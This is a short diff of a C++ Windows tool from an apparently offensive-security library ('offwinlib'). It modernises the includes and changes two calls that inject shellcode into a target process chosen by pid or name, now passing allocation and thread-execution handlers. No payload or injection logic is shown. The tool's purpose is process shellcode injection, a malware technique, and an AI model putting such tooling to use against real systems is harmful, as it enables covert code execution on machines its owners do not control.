@@ -1,12 +1,4 @@
-#include <exception>
-#include <format>
-#include <fstream>
-#include <iostream>
-#include <stdint.h>
-#include <string>
-#include <string_view>
-#include <vector>
-
+import std;
 import offwinlib;
 
 static void print_usage()
@@ -45,7 +37,7 @@ int wmain(int argc, wchar_t* argv[])
 		{
 			auto pid = std::stoi(std::wstring{args[3]});
 			std::wcout << std::format(LR"([*] Injecting shellcode into process with pid {}...)", pid) << std::endl;
-			owl::injection::shellcode_inject(pid, shellcode);
+			owl::injection::shellcode_inject(pid, shellcode, std::make_unique<owl::injection::AllocAllocationHandler>(), std::make_unique<owl::injection::ThreadExecutionHandler>());
 			std::wcout << L"[+] Shellcode injected." << std::endl;
 		}
 		else if (command == L"name")
@@ -61,7 +53,7 @@ int wmain(int argc, wchar_t* argv[])
 			std::wcout << std::format(LR"([+] Number of processes found with the specified name: {})", pids.size()) << std::endl;
 
 			std::wcout << std::format(LR"([*] Injecting shellcode into process with pid {}...)", pids[0]) << std::endl;
-			owl::injection::shellcode_inject(pids[0], shellcode);
+			owl::injection::shellcode_inject(pids[0], shellcode, std::make_unique<owl::injection::AllocAllocationHandler>(), std::make_unique<owl::injection::ThreadExecutionHandler>());
 			std::wcout << L"[+] Shellcode injected." << std::endl;
 		}
 	}
